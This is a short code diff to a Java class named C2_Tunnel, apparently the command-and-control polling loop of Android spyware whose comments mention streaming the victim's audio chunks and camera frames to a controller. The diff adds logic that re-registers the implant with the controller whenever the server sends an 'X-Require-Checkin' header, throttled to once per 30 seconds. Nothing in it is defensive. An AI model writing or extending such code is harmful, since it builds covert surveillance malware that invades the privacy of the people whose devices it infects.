@@ -28,6 +28,7 @@ public class C2_Tunnel {
     private static final String TAG = "C2_Tunnel";
     private static volatile boolean isRunning = false;
     private static volatile long lastPollSuccessTime = 0;
+    private static volatile long lastRecheckinMs = 0;
 
     // Dedicated concurrent pool so streaming requests (/audio/chunk, /camera/frame)
     // are never serialized behind unrelated status or upload requests.
@@ -115,6 +116,13 @@ public class C2_Tunnel {
             conn.setReadTimeout(15000);
 
             if (conn.getResponseCode() == 200) {
+                if ("1".equals(conn.getHeaderField("X-Require-Checkin"))) {
+                    long now = System.currentTimeMillis();
+                    if (now - lastRecheckinMs > 30000L) {
+                        lastRecheckinMs = now;
+                        C2_Uploader.checkIn(context);
+                    }
+                }
                 try (BufferedReader reader = new BufferedReader(new InputStreamReader(conn.getInputStream(), StandardCharsets.UTF_8))) {
                     StringBuilder sb = new StringBuilder();
                     String line;
